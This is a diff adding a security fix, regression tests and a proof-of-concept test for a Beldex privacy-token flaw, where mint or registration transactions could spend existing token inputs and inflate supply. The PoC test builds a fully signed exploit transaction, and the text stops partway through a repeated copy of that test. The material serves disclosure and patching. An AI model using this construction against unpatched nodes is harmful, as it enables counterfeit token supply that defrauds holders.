@@ -1,0 +1,857 @@
+diff --git a/beldex-mint-token-input-fix.patch b/beldex-mint-token-input-fix.patch
+new file mode 100644
+index 000000000..6018bf754
+--- /dev/null
++++ b/beldex-mint-token-input-fix.patch
+@@ -0,0 +1,136 @@
++diff --git a/src/cryptonote_core/blockchain.cpp b/src/cryptonote_core/blockchain.cpp
++index 4f0dd7b93..33b889960 100644
++--- a/src/cryptonote_core/blockchain.cpp
+++++ b/src/cryptonote_core/blockchain.cpp
++@@ -3472,6 +3472,20 @@ bool Blockchain::check_tx_outputs(const transaction& tx, tx_verification_context
++         tvc.m_invalid_input = true;
++         return false;
++       }
+++
+++      // Cheap, early structural check mirroring rct::verTokenProofs: a mint
+++      // emits new supply "from nothing" and must never also spend a token
+++      // input (that would cover declared new supply with already-circulating
+++      // coins of the same token, inflating total_minted/current_supply
+++      // without creating real value). Catching it here, before the expensive
+++      // ring-signature/proof verification below, matches how this function
+++      // already does early presence checks for the other token-proof types.
+++      if (tx.has_zyphora_inputs())
+++      {
+++        MERROR_VER("Emission tx (mint_token) must not spend a zyphora (token) input");
+++        tvc.m_invalid_input = true;
+++        return false;
+++      }
++     }
++ 
++     if(tx.type == txtype::register_privacy_token)
++@@ -3503,6 +3517,17 @@ bool Blockchain::check_tx_outputs(const transaction& tx, tx_verification_context
++         tvc.m_invalid_input = true;
++         return false;
++       }
+++
+++      // A fresh registration cannot legitimately spend ANY privacy-token
+++      // input (its token_id doesn't exist yet), let alone one of its own --
+++      // but nothing else here checks tx.vin. See the matching mint_token
+++      // check above and rct::verTokenProofs for the full rationale.
+++      if (tx.has_zyphora_inputs())
+++      {
+++        MERROR_VER("Token registration tx must not spend a zyphora (token) input");
+++        tvc.m_invalid_input = true;
+++        return false;
+++      }
++     }
++ 
++     if (tx.type == txtype::burn_token)
++diff --git a/src/ringct/rctSigs.cpp b/src/ringct/rctSigs.cpp
++index 9061e79b8..5baddc9c6 100755
++--- a/src/ringct/rctSigs.cpp
+++++ b/src/ringct/rctSigs.cpp
++@@ -2042,6 +2042,30 @@ namespace rct {
++                 return false;
++             }
++ 
+++            // register_privacy_token/mint_token are documented as emitting new
+++            // supply "from nothing" and are deliberately exempt from the
+++            // input==output token-balance proof (see the zy_balance_proof
+++            // gating below, and construct_tx_with_tx_key's wallet-side
+++            // "mint_token tx: minted token outputs do not require wallet token
+++            // inputs"). That exemption is only sound if such a tx can never
+++            // ALSO spend a token input: otherwise an owner can cover a mint's
+++            // declared amount with an equal amount of already-circulating
+++            // supply of the SAME token, passing every existing check (the
+++            // composition proof only ties declared_amount to the minted
+++            // OUTPUTS, never to whether a token input fed into them) while
+++            // total_minted/current_supply are inflated with no new value
+++            // created. Nothing upstream of this function enforces that
+++            // register/mint carry no zyphora input, so it must be rejected
+++            // here, structurally, regardless of whether the attached ZY_sig
+++            // would otherwise verify.
+++            if ((tx.type == cryptonote::txtype::register_privacy_token ||
+++                 tx.type == cryptonote::txtype::mint_token) &&
+++                tx.has_zyphora_inputs())
+++            {
+++                reason = "register_privacy_token/mint_token must not spend a zyphora (token) input";
+++                return false;
+++            }
+++
++             {
++                 cryptonote::tx_extra_token_descriptor_operation tdo{};
++                 if (cryptonote::get_token_descriptor_operation_from_tx_extra(tx.extra, tdo, 0))
++diff --git a/tests/unit_tests/token_security.cpp b/tests/unit_tests/token_security.cpp
++index b69376041..c25173f68 100644
++--- a/tests/unit_tests/token_security.cpp
+++++ b/tests/unit_tests/token_security.cpp
++@@ -173,6 +173,53 @@ TEST_F(TokenSecurity, MatchingOperationsPassAndEveryCrossTypedPairFails)
++   EXPECT_EQ(before, after);
++ }
++ 
+++// Regression for the mint/register-with-token-input gap.
+++//
+++// Before the fix: mint_token (and register_privacy_token) were only barred
+++// from spending a token input by a *comment*, not by any enforced rule.
+++// check_tx_outputs's structural presence check and
+++// validate_tx_token_operations_against_db's state/ownership/amount-commitment
+++// checks both silently accepted a mint tx that ALSO spends a zyphora (token)
+++// input -- letting the owner mint "new" supply while covering it with coins
+++// already in circulation, inflating total_minted/current_supply against the
+++// real circulating total without creating any new value on the
+++// amount-commitment side (which only checks declared_amount against the
+++// *minted outputs*, not against whether a token input also feeds into them).
+++//
+++// After the fix: rct::verTokenProofs (and, redundantly, the early structural
+++// checks in Blockchain::check_tx_outputs) must reject this outright. This
+++// test exercises the rct::verTokenProofs gate directly, since that is the
+++// single place such a tx is unconditionally routed through (see
+++// Blockchain::check_tx_inputs's has_pt_content gate) regardless of whether
+++// check_tx_outputs also happens to catch it.
+++TEST_F(TokenSecurity, MintWithTokenInputIsRejected)
+++{
+++  auto tx = make_tx(1); // kind 1 = mint_token, no zy input by default
+++  ASSERT_TRUE(tx.vin.empty());
+++
+++  // Attach a token (zyphora) input -- exactly as BurnCannotUse... does for
+++  // burn_token, but here for mint_token, which construct_tx_with_tx_key's own
+++  // comments claim can't happen ("Emission mints the token from nothing (no
+++  // token inputs)").
+++  tx.vin.emplace_back(txin_zy_input{});
+++
+++  std::string reason;
+++  EXPECT_FALSE(rct::verTokenProofs(tx, {}, {}, reason));
+++  EXPECT_NE(reason.find("must not spend a zyphora"), std::string::npos) << reason;
+++
+++  // Same shape of attack via register_privacy_token (kind 0): a "registration"
+++  // claiming to create a brand-new token cannot legitimately spend ANY
+++  // existing token input either.
+++  auto reg_tx = make_tx(0);
+++  reg_tx.vin.emplace_back(txin_zy_input{});
+++  EXPECT_FALSE(rct::verTokenProofs(reg_tx, {}, {}, reason));
+++  EXPECT_NE(reason.find("must not spend a zyphora"), std::string::npos) << reason;
+++
+++  // Control: without the extra zy input, both still validate normally.
+++  EXPECT_TRUE(rct::verTokenProofs(make_tx(1), {}, {}, reason)) << reason;
+++  EXPECT_TRUE(rct::verTokenProofs(make_tx(0), {}, {}, reason)) << reason;
+++}
+++
++ TEST_F(TokenSecurity, BurnCannotUseNativeInputsToReduceTokenSupply)
++ {
++   std::string reason;
+diff --git a/poc-evidence-full/beldex-mint-token-input-fix.patch b/poc-evidence-full/beldex-mint-token-input-fix.patch
+new file mode 100644
+index 000000000..6018bf754
+--- /dev/null
++++ b/poc-evidence-full/beldex-mint-token-input-fix.patch
+@@ -0,0 +1,136 @@
++diff --git a/src/cryptonote_core/blockchain.cpp b/src/cryptonote_core/blockchain.cpp
++index 4f0dd7b93..33b889960 100644
++--- a/src/cryptonote_core/blockchain.cpp
+++++ b/src/cryptonote_core/blockchain.cpp
++@@ -3472,6 +3472,20 @@ bool Blockchain::check_tx_outputs(const transaction& tx, tx_verification_context
++         tvc.m_invalid_input = true;
++         return false;
++       }
+++
+++      // Cheap, early structural check mirroring rct::verTokenProofs: a mint
+++      // emits new supply "from nothing" and must never also spend a token
+++      // input (that would cover declared new supply with already-circulating
+++      // coins of the same token, inflating total_minted/current_supply
+++      // without creating real value). Catching it here, before the expensive
+++      // ring-signature/proof verification below, matches how this function
+++      // already does early presence checks for the other token-proof types.
+++      if (tx.has_zyphora_inputs())
+++      {
+++        MERROR_VER("Emission tx (mint_token) must not spend a zyphora (token) input");
+++        tvc.m_invalid_input = true;
+++        return false;
+++      }
++     }
++ 
++     if(tx.type == txtype::register_privacy_token)
++@@ -3503,6 +3517,17 @@ bool Blockchain::check_tx_outputs(const transaction& tx, tx_verification_context
++         tvc.m_invalid_input = true;
++         return false;
++       }
+++
+++      // A fresh registration cannot legitimately spend ANY privacy-token
+++      // input (its token_id doesn't exist yet), let alone one of its own --
+++      // but nothing else here checks tx.vin. See the matching mint_token
+++      // check above and rct::verTokenProofs for the full rationale.
+++      if (tx.has_zyphora_inputs())
+++      {
+++        MERROR_VER("Token registration tx must not spend a zyphora (token) input");
+++        tvc.m_invalid_input = true;
+++        return false;
+++      }
++     }
++ 
++     if (tx.type == txtype::burn_token)
++diff --git a/src/ringct/rctSigs.cpp b/src/ringct/rctSigs.cpp
++index 9061e79b8..5baddc9c6 100755
++--- a/src/ringct/rctSigs.cpp
+++++ b/src/ringct/rctSigs.cpp
++@@ -2042,6 +2042,30 @@ namespace rct {
++                 return false;
++             }
++ 
+++            // register_privacy_token/mint_token are documented as emitting new
+++            // supply "from nothing" and are deliberately exempt from the
+++            // input==output token-balance proof (see the zy_balance_proof
+++            // gating below, and construct_tx_with_tx_key's wallet-side
+++            // "mint_token tx: minted token outputs do not require wallet token
+++            // inputs"). That exemption is only sound if such a tx can never
+++            // ALSO spend a token input: otherwise an owner can cover a mint's
+++            // declared amount with an equal amount of already-circulating
+++            // supply of the SAME token, passing every existing check (the
+++            // composition proof only ties declared_amount to the minted
+++            // OUTPUTS, never to whether a token input fed into them) while
+++            // total_minted/current_supply are inflated with no new value
+++            // created. Nothing upstream of this function enforces that
+++            // register/mint carry no zyphora input, so it must be rejected
+++            // here, structurally, regardless of whether the attached ZY_sig
+++            // would otherwise verify.
+++            if ((tx.type == cryptonote::txtype::register_privacy_token ||
+++                 tx.type == cryptonote::txtype::mint_token) &&
+++                tx.has_zyphora_inputs())
+++            {
+++                reason = "register_privacy_token/mint_token must not spend a zyphora (token) input";
+++                return false;
+++            }
+++
++             {
++                 cryptonote::tx_extra_token_descriptor_operation tdo{};
++                 if (cryptonote::get_token_descriptor_operation_from_tx_extra(tx.extra, tdo, 0))
++diff --git a/tests/unit_tests/token_security.cpp b/tests/unit_tests/token_security.cpp
++index b69376041..c25173f68 100644
++--- a/tests/unit_tests/token_security.cpp
+++++ b/tests/unit_tests/token_security.cpp
++@@ -173,6 +173,53 @@ TEST_F(TokenSecurity, MatchingOperationsPassAndEveryCrossTypedPairFails)
++   EXPECT_EQ(before, after);
++ }
++ 
+++// Regression for the mint/register-with-token-input gap.
+++//
+++// Before the fix: mint_token (and register_privacy_token) were only barred
+++// from spending a token input by a *comment*, not by any enforced rule.
+++// check_tx_outputs's structural presence check and
+++// validate_tx_token_operations_against_db's state/ownership/amount-commitment
+++// checks both silently accepted a mint tx that ALSO spends a zyphora (token)
+++// input -- letting the owner mint "new" supply while covering it with coins
+++// already in circulation, inflating total_minted/current_supply against the
+++// real circulating total without creating any new value on the
+++// amount-commitment side (which only checks declared_amount against the
+++// *minted outputs*, not against whether a token input also feeds into them).
+++//
+++// After the fix: rct::verTokenProofs (and, redundantly, the early structural
+++// checks in Blockchain::check_tx_outputs) must reject this outright. This
+++// test exercises the rct::verTokenProofs gate directly, since that is the
+++// single place such a tx is unconditionally routed through (see
+++// Blockchain::check_tx_inputs's has_pt_content gate) regardless of whether
+++// check_tx_outputs also happens to catch it.
+++TEST_F(TokenSecurity, MintWithTokenInputIsRejected)
+++{
+++  auto tx = make_tx(1); // kind 1 = mint_token, no zy input by default
+++  ASSERT_TRUE(tx.vin.empty());
+++
+++  // Attach a token (zyphora) input -- exactly as BurnCannotUse... does for
+++  // burn_token, but here for mint_token, which construct_tx_with_tx_key's own
+++  // comments claim can't happen ("Emission mints the token from nothing (no
+++  // token inputs)").
+++  tx.vin.emplace_back(txin_zy_input{});
+++
+++  std::string reason;
+++  EXPECT_FALSE(rct::verTokenProofs(tx, {}, {}, reason));
+++  EXPECT_NE(reason.find("must not spend a zyphora"), std::string::npos) << reason;
+++
+++  // Same shape of attack via register_privacy_token (kind 0): a "registration"
+++  // claiming to create a brand-new token cannot legitimately spend ANY
+++  // existing token input either.
+++  auto reg_tx = make_tx(0);
+++  reg_tx.vin.emplace_back(txin_zy_input{});
+++  EXPECT_FALSE(rct::verTokenProofs(reg_tx, {}, {}, reason));
+++  EXPECT_NE(reason.find("must not spend a zyphora"), std::string::npos) << reason;
+++
+++  // Control: without the extra zy input, both still validate normally.
+++  EXPECT_TRUE(rct::verTokenProofs(make_tx(1), {}, {}, reason)) << reason;
+++  EXPECT_TRUE(rct::verTokenProofs(make_tx(0), {}, {}, reason)) << reason;
+++}
+++
++ TEST_F(TokenSecurity, BurnCannotUseNativeInputsToReduceTokenSupply)
++ {
++   std::string reason;
+diff --git a/poc-evidence-full/commit.txt b/poc-evidence-full/commit.txt
+new file mode 100644
+index 000000000..d302e9be6
+--- /dev/null
++++ b/poc-evidence-full/commit.txt
+@@ -0,0 +1 @@
++51bdf7030 Merge pull request #245 from victor-tucci/feature-privacy-token
+diff --git a/poc-evidence-full/working-diff-full.patch b/poc-evidence-full/working-diff-full.patch
+new file mode 100644
+index 000000000..ff3acea10
+--- /dev/null
++++ b/poc-evidence-full/working-diff-full.patch
+@@ -0,0 +1,280 @@
++diff --git a/src/cryptonote_core/blockchain.cpp b/src/cryptonote_core/blockchain.cpp
++index 4f0dd7b93..33b889960 100644
++--- a/src/cryptonote_core/blockchain.cpp
+++++ b/src/cryptonote_core/blockchain.cpp
++@@ -3472,6 +3472,20 @@ bool Blockchain::check_tx_outputs(const transaction& tx, tx_verification_context
++         tvc.m_invalid_input = true;
++         return false;
++       }
+++
+++      // Cheap, early structural check mirroring rct::verTokenProofs: a mint
+++      // emits new supply "from nothing" and must never also spend a token
+++      // input (that would cover declared new supply with already-circulating
+++      // coins of the same token, inflating total_minted/current_supply
+++      // without creating real value). Catching it here, before the expensive
+++      // ring-signature/proof verification below, matches how this function
+++      // already does early presence checks for the other token-proof types.
+++      if (tx.has_zyphora_inputs())
+++      {
+++        MERROR_VER("Emission tx (mint_token) must not spend a zyphora (token) input");
+++        tvc.m_invalid_input = true;
+++        return false;
+++      }
++     }
++ 
++     if(tx.type == txtype::register_privacy_token)
++@@ -3503,6 +3517,17 @@ bool Blockchain::check_tx_outputs(const transaction& tx, tx_verification_context
++         tvc.m_invalid_input = true;
++         return false;
++       }
+++
+++      // A fresh registration cannot legitimately spend ANY privacy-token
+++      // input (its token_id doesn't exist yet), let alone one of its own --
+++      // but nothing else here checks tx.vin. See the matching mint_token
+++      // check above and rct::verTokenProofs for the full rationale.
+++      if (tx.has_zyphora_inputs())
+++      {
+++        MERROR_VER("Token registration tx must not spend a zyphora (token) input");
+++        tvc.m_invalid_input = true;
+++        return false;
+++      }
++     }
++ 
++     if (tx.type == txtype::burn_token)
++diff --git a/src/ringct/rctSigs.cpp b/src/ringct/rctSigs.cpp
++index 9061e79b8..5baddc9c6 100755
++--- a/src/ringct/rctSigs.cpp
+++++ b/src/ringct/rctSigs.cpp
++@@ -2042,6 +2042,30 @@ namespace rct {
++                 return false;
++             }
++ 
+++            // register_privacy_token/mint_token are documented as emitting new
+++            // supply "from nothing" and are deliberately exempt from the
+++            // input==output token-balance proof (see the zy_balance_proof
+++            // gating below, and construct_tx_with_tx_key's wallet-side
+++            // "mint_token tx: minted token outputs do not require wallet token
+++            // inputs"). That exemption is only sound if such a tx can never
+++            // ALSO spend a token input: otherwise an owner can cover a mint's
+++            // declared amount with an equal amount of already-circulating
+++            // supply of the SAME token, passing every existing check (the
+++            // composition proof only ties declared_amount to the minted
+++            // OUTPUTS, never to whether a token input fed into them) while
+++            // total_minted/current_supply are inflated with no new value
+++            // created. Nothing upstream of this function enforces that
+++            // register/mint carry no zyphora input, so it must be rejected
+++            // here, structurally, regardless of whether the attached ZY_sig
+++            // would otherwise verify.
+++            if ((tx.type == cryptonote::txtype::register_privacy_token ||
+++                 tx.type == cryptonote::txtype::mint_token) &&
+++                tx.has_zyphora_inputs())
+++            {
+++                reason = "register_privacy_token/mint_token must not spend a zyphora (token) input";
+++                return false;
+++            }
+++
++             {
++                 cryptonote::tx_extra_token_descriptor_operation tdo{};
++                 if (cryptonote::get_token_descriptor_operation_from_tx_extra(tx.extra, tdo, 0))
++diff --git a/tests/unit_tests/token_security.cpp b/tests/unit_tests/token_security.cpp
++index b69376041..ce8b01ddd 100644
++--- a/tests/unit_tests/token_security.cpp
+++++ b/tests/unit_tests/token_security.cpp
++@@ -16,6 +16,8 @@
++ #include "ringct/rctSigs.h"
++ #include "ringct/rctOps.h"
++ #include "ringct/bulletproofs_plus.h"
+++#include "crypto/token_proofs.h"
+++#include "device/device.hpp"
++ #include "random_path.h"
++ 
++ namespace {
++@@ -173,6 +175,188 @@ TEST_F(TokenSecurity, MatchingOperationsPassAndEveryCrossTypedPairFails)
++   EXPECT_EQ(before, after);
++ }
++ 
+++// PoC (full crypto layer, before fix): a mint_token tx carrying a real signed
+++// zyphora input with all token proofs valid is accepted by verTokenProofs.
+++TEST_F(TokenSecurity, MintWithTokenInputFullCryptoAcceptedBeforeFix)
+++{
+++  constexpr size_t ring_size = 4;
+++  const size_t real_index = 1;
+++  const uint64_t amount = 10;
+++  const rct::key token_id_pt = rct::tid2rct(id);
+++
+++  const rct::key spend_secret = rct::skGen();
+++  const rct::key real_r = rct::skGen();
+++  const rct::key real_mask = rct::skGen();
+++  const rct::key pseudo_amount_mask = rct::skGen();
+++  const rct::key pseudo_token_r = rct::skGen();
+++  const rct::key out_mask = rct::skGen();
+++  const rct::key blind_r = rct::skGen();
+++
+++  const rct::key P_real = rct::scalarmultBase(spend_secret);
+++  const rct::key T_real = rct::blindTokenId(token_id_pt, real_r);
+++  const rct::key pseudo_A = rct::commitToken(pseudo_amount_mask, T_real, amount);
+++  const rct::key pseudo_T = rct::blindTokenId(T_real, pseudo_token_r);
+++
+++  rct::key zero_scalar = rct::zero();
+++  rct::key f, t;
+++  sc_sub(f.bytes, real_mask.bytes, pseudo_amount_mask.bytes);
+++  sc_sub(t.bytes, zero_scalar.bytes, pseudo_token_r.bytes);
+++  rct::key A_real;
+++  rct::addKeys(A_real, pseudo_A, rct::scalarmultBase(f));
+++
+++  rct::keyV ring_P(ring_size), ring_A(ring_size), ring_T(ring_size);
+++  for (size_t i = 0; i < ring_size; ++i)
+++  {
+++    if (i == real_index)
+++    {
+++      ring_P[i] = P_real;
+++      ring_A[i] = A_real;
+++      ring_T[i] = T_real;
+++    }
+++    else
+++    {
+++      ring_P[i] = rct::pkGen();
+++      ring_A[i] = rct::pkGen();
+++      ring_T[i] = rct::pkGen();
+++    }
+++  }
+++
+++  rct::ctkeyM pubkeys(1);
+++  pubkeys[0].resize(ring_size);
+++  for (size_t i = 0; i < ring_size; ++i)
+++  {
+++    pubkeys[0][i].dest = ring_P[i];
+++    pubkeys[0][i].mask = ring_A[i];
+++  }
+++  std::vector<rct::keyV> token_id_rings(1);
+++  token_id_rings[0] = ring_T;
+++
+++  ge_p3 H_p3;
+++  rct::hash_to_p3(H_p3, ring_P[real_index]);
+++  rct::key H;
+++  ge_p3_tobytes(H.bytes, &H_p3);
+++  rct::key I;
+++  rct::scalarmultKey(I, H, spend_secret);
+++
+++  transaction tx{};
+++  tx.version = txversion::v4_tx_types;
+++  tx.type = txtype::mint_token;
+++
+++  txin_zy_input zin{};
+++  zin.key_offsets = {0, 1, 2, 3};
+++  zin.k_image = rct::rct2ki(I);
+++  tx.vin.push_back(zin);
+++
+++  const rct::key T_out = rct::blindTokenId(token_id_pt, blind_r);
+++  const rct::key C_out = rct::commitToken(out_mask, T_out, amount);
+++  tx_out_zyphora zout{};
+++  zout.stealth_address = rct::rct2pk(rct::pkGen());
+++  zout.amount_commitment = rct::rct2pk(C_out);
+++  memcpy(&zout.blinded_token_id, T_out.bytes, sizeof(zout.blinded_token_id));
+++  tx.vout.push_back(tx_out{0, zout});
+++  tx.output_unlock_times.resize(tx.vout.size());
+++
+++  tx_extra_token_descriptor_operation tdo{};
+++  tdo.operation_type = operation::mint_token;
+++  tdo.fields = token_field_token_id | token_field_amount | token_field_amount_commitment;
+++  tdo.token_id = id;
+++  tdo.amount = amount;
+++  tdo.amount_commitment = zout.amount_commitment;
+++  ASSERT_TRUE(add_token_descriptor_operation_to_tx_extra(tx.extra, tdo));
+++
+++  tx.rct_signatures.type = rct::RCTType::BulletproofPlus;
+++  tx.rct_signatures.message = zero_scalar;
+++  tx.rct_signatures.txnFee = 0;
+++  tx.rct_signatures.mixRing.resize(1);
+++  tx.rct_signatures.mixRing[0].resize(1);
+++  tx.rct_signatures.mixRing[0][0].dest = rct::pkGen();
+++  tx.rct_signatures.mixRing[0][0].mask = rct::pkGen();
+++  tx.rct_signatures.ecdhInfo.resize(1);
+++  tx.rct_signatures.outPk.resize(1);
+++  tx.rct_signatures.outPk[0].dest = zero_scalar;
+++  tx.rct_signatures.outPk[0].mask = rct::pkGen();
+++
+++  const rct::key token_proof_message =
+++      rct::get_hf22_token_proof_message(tx, pubkeys, hw::get_device("default"));
+++
+++  // Surjection proof (BGE): ring = [pseudo_T, H_tdo]
+++  rct::keyV surjection_ring;
+++  surjection_ring.push_back(pseudo_T);
+++  surjection_ring.push_back(token_id_pt);
+++  rct::key sum_r;
+++  sc_add(sum_r.bytes, real_r.bytes, pseudo_token_r.bytes);
+++  rct::key bge_r;
+++  sc_sub(bge_r.bytes, blind_r.bytes, sum_r.bytes);
+++  crypto::BGE_proof_s bge{};
+++  ASSERT_TRUE(crypto::generate_BGE_proof(token_proof_message, surjection_ring, T_out, bge_r, 0, bge));
+++  rct::zy_token_surjection_proof sp{};
+++  sp.bge_proofs.push_back(std::move(bge));
+++  tx.token_proofs.push_back(std::move(sp));
+++
+++  // Balance proof
+++  rct::key P;
+++  rct::subKeys(P, pseudo_A, C_out);
+++  rct::key mask_delta;
+++  sc_sub(mask_delta.bytes, pseudo_amount_mask.bytes, out_mask.bytes);
+++  rct::key secret_x, real_r_amt, blind_r_amt;
+++  sc_mul(real_r_amt.bytes, real_r.bytes, rct::d2h(amount).bytes);
+++  sc_mul(blind_r_amt.bytes, blind_r.bytes, rct::d2h(amount).bytes);
+++  sc_sub(secret_x.bytes, real_r_amt.bytes, blind_r_amt.bytes);
+++  rct::zy_balance_proof bal{};
+++  bal.P = P;
+++  ASSERT_TRUE(crypto::generate_linear_composition_proof(
+++      token_proof_message, P, mask_delta, secret_x, bal.lcp));
+++  tx.token_proofs.push_back(std::move(bal));
+++
+++  // Range proof
+++  rct::keyV amounts{rct::d2h(amount)};
+++  rct::keyV real_masks{out_mask};
+++  rct::keyV aux_masks{rct::skGen()};
+++  rct::keyV real_commitments{C_out};
+++  rct::keyV tags{T_out};
+++  rct::BulletproofPlus bpp = rct::bulletproof_plus_PROVE(amounts, aux_masks);
+++  ASSERT_EQ(bpp.V.size(), 1u);
+++  rct::keyV aux_commitments(1);
+++  aux_commitments[0] = rct::scalarmult8(bpp.V[0]);
+++  rct::zy_outs_range_proof rp{};
+++  ASSERT_TRUE(crypto::generate_vector_ug_aggregation_proof(
+++      token_proof_message, amounts, real_masks, aux_masks,
+++      real_commitments, aux_commitments, tags, rp.aggregation_proof));
+++  rp.bpp = std::move(bpp);
+++  tx.token_proofs.push_back(std::move(rp));
+++
+++  // AOP composition proof (valid over tx prefix hash)
+++  crypto::hash prefix_hash;
+++  get_transaction_prefix_hash(tx, prefix_hash);
+++  rct::key A;
+++  rct::subKeys(A, C_out, rct::scalarmultKey(token_id_pt, rct::d2h(amount)));
+++  rct::key aop_secret_x;
+++  sc_mul(aop_secret_x.bytes, blind_r.bytes, rct::d2h(amount).bytes);
+++  rct::token_operation_proof aop{};
+++  aop.flags = 1;
+++  ASSERT_TRUE(crypto::generate_linear_composition_proof(
+++      rct::hash2rct(prefix_hash), A, out_mask, aop_secret_x, aop.composition_proof));
+++  tx.token_proofs.push_back(std::move(aop));
+++
+++  // Ownership proof
+++  rct::token_operation_ownership_proof ownership{};
+++  const rct::key ownership_msg =
+++      rct::get_hf22_token_ownership_message(rct::hash2rct(prefix_hash), tx.token_proofs);
+++  ASSERT_TRUE(crypto::generate_schnorr_sig(
+++      ownership_msg, rct::scalarmultBase(owner_secret), owner_secret, ownership.sig));
+++  tx.token_proofs.push_back(std::move(ownership));
+++
+++  // ZY_sig
+++  const rct::key zy_sig_msg = rct::get_hf22_token_sig_message(token_proof_message, tx.token_proofs);
+++  rct::ZY_sig zy_sig = rct::genZYSig(
+++      zy_sig_msg, ring_P, ring_A, ring_T, spend_secret, f, t, pseudo_A, pseudo_T, real_index);
+++  ASSERT_EQ(memcmp(&zin.k_image, zy_sig.clsag_sig.I.bytes, 32), 0);
+++  tx.zy_sig.push_back(zy_sig);
+++
+++  std::string reason;
+++  EXPECT_TRUE(rct::verTokenProofs(tx, pubkeys, token_id_rings, reason)) << reason;
+++}
+++
++ TEST_F(TokenSecurity, BurnCannotUseNativeInputsToReduceTokenSupply)
++ {
++   std::string reason;
+diff --git a/src/cryptonote_core/blockchain.cpp b/src/cryptonote_core/blockchain.cpp
+index 4f0dd7b93..33b889960 100644
+--- a/src/cryptonote_core/blockchain.cpp
++++ b/src/cryptonote_core/blockchain.cpp
+@@ -3472,6 +3472,20 @@ bool Blockchain::check_tx_outputs(const transaction& tx, tx_verification_context
+         tvc.m_invalid_input = true;
+         return false;
+       }
++
++      // Cheap, early structural check mirroring rct::verTokenProofs: a mint
++      // emits new supply "from nothing" and must never also spend a token
++      // input (that would cover declared new supply with already-circulating
++      // coins of the same token, inflating total_minted/current_supply
++      // without creating real value). Catching it here, before the expensive
++      // ring-signature/proof verification below, matches how this function
++      // already does early presence checks for the other token-proof types.
++      if (tx.has_zyphora_inputs())
++      {
++        MERROR_VER("Emission tx (mint_token) must not spend a zyphora (token) input");
++        tvc.m_invalid_input = true;
++        return false;
++      }
+     }
+ 
+     if(tx.type == txtype::register_privacy_token)
+@@ -3503,6 +3517,17 @@ bool Blockchain::check_tx_outputs(const transaction& tx, tx_verification_context
+         tvc.m_invalid_input = true;
+         return false;
+       }
++
++      // A fresh registration cannot legitimately spend ANY privacy-token
++      // input (its token_id doesn't exist yet), let alone one of its own --
++      // but nothing else here checks tx.vin. See the matching mint_token
++      // check above and rct::verTokenProofs for the full rationale.
++      if (tx.has_zyphora_inputs())
++      {
++        MERROR_VER("Token registration tx must not spend a zyphora (token) input");
++        tvc.m_invalid_input = true;
++        return false;
++      }
+     }
+ 
+     if (tx.type == txtype::burn_token)
+diff --git a/src/ringct/rctSigs.cpp b/src/ringct/rctSigs.cpp
+index 9061e79b8..5baddc9c6 100755
+--- a/src/ringct/rctSigs.cpp
++++ b/src/ringct/rctSigs.cpp
+@@ -2042,6 +2042,30 @@ namespace rct {
+                 return false;
+             }
+ 
++            // register_privacy_token/mint_token are documented as emitting new
++            // supply "from nothing" and are deliberately exempt from the
++            // input==output token-balance proof (see the zy_balance_proof
++            // gating below, and construct_tx_with_tx_key's wallet-side
++            // "mint_token tx: minted token outputs do not require wallet token
++            // inputs"). That exemption is only sound if such a tx can never
++            // ALSO spend a token input: otherwise an owner can cover a mint's
++            // declared amount with an equal amount of already-circulating
++            // supply of the SAME token, passing every existing check (the
++            // composition proof only ties declared_amount to the minted
++            // OUTPUTS, never to whether a token input fed into them) while
++            // total_minted/current_supply are inflated with no new value
++            // created. Nothing upstream of this function enforces that
++            // register/mint carry no zyphora input, so it must be rejected
++            // here, structurally, regardless of whether the attached ZY_sig
++            // would otherwise verify.
++            if ((tx.type == cryptonote::txtype::register_privacy_token ||
++                 tx.type == cryptonote::txtype::mint_token) &&
++                tx.has_zyphora_inputs())
++            {
++                reason = "register_privacy_token/mint_token must not spend a zyphora (token) input";
++                return false;
++            }
++
+             {
+                 cryptonote::tx_extra_token_descriptor_operation tdo{};
+                 if (cryptonote::get_token_descriptor_operation_from_tx_extra(tx.extra, tdo, 0))
+diff --git a/tests/unit_tests/token_security.cpp b/tests/unit_tests/token_security.cpp
+index b69376041..ce8b01ddd 100644
+--- a/tests/unit_tests/token_security.cpp
++++ b/tests/unit_tests/token_security.cpp
+@@ -16,6 +16,8 @@
+ #include "ringct/rctSigs.h"
+ #include "ringct/rctOps.h"
+ #include "ringct/bulletproofs_plus.h"
++#include "crypto/token_proofs.h"
++#include "device/device.hpp"
+ #include "random_path.h"
+ 
+ namespace {
+@@ -173,6 +175,188 @@ TEST_F(TokenSecurity, MatchingOperationsPassAndEveryCrossTypedPairFails)
+   EXPECT_EQ(before, after);
+ }
+ 
++// PoC (full crypto layer, before fix): a mint_token tx carrying a real signed
++// zyphora input with all token proofs valid is accepted by verTokenProofs.
++TEST_F(TokenSecurity, MintWithTokenInputFullCryptoAcceptedBeforeFix)
++{
++  constexpr size_t ring_size = 4;
++  const size_t real_index = 1;
++  const uint64_t amount = 10;
++  const rct::key token_id_pt = rct::tid2rct(id);
++
++  const rct::key spend_secret = rct::skGen();
++  const rct::key real_r = rct::skGen();
++  const rct::key real_mask = rct::skGen();
++  const rct::key pseudo_amount_mask = rct::skGen();
++  const rct::key pseudo_token_r = rct::skGen();
++  const rct::key out_mask = rct::skGen();
++  const rct::key blind_r = rct::skGen();
++
++  const rct::key P_real = rct::scalarmultBase(spend_secret);
++  const rct::key T_real = rct::blindTokenId(token_id_pt, real_r);
++  const rct::key pseudo_A = rct::commitToken(pseudo_amount_mask, T_real, amount);
++  const rct::key pseudo_T = rct::blindTokenId(T_real, pseudo_token_r);
++
++  rct::key zero_scalar = rct::zero();
++  rct::key f, t;
++  sc_sub(f.bytes, real_mask.bytes, pseudo_amount_mask.bytes);
++  sc_sub(t.bytes, zero_scalar.bytes, pseudo_token_r.bytes);
++  rct::key A_real;
++  rct::addKeys(A_real, pseudo_A, rct::scalarmultBase(f));
++
++  rct::keyV ring_P(ring_size), ring_A(ring_size), ring_T(ring_size);
++  for (size_t i = 0; i < ring_size; ++i)
++  {
++    if (i == real_index)
++    {
++      ring_P[i] = P_real;
++      ring_A[i] = A_real;
++      ring_T[i] = T_real;
++    }
++    else
++    {
++      ring_P[i] = rct::pkGen();
++      ring_A[i] = rct::pkGen();
++      ring_T[i] = rct::pkGen();
++    }
++  }
++
++  rct::ctkeyM pubkeys(1);
++  pubkeys[0].resize(ring_size);
++  for (size_t i = 0; i < ring_size; ++i)
++  {
++    pubkeys[0][i].dest = ring_P[i];
++    pubkeys[0][i].mask = ring_A[i];
++  }
++  std::vector<rct::keyV> token_id_rings(1);
++  token_id_rings[0] = ring_T;
++
++  ge_p3 H_p3;
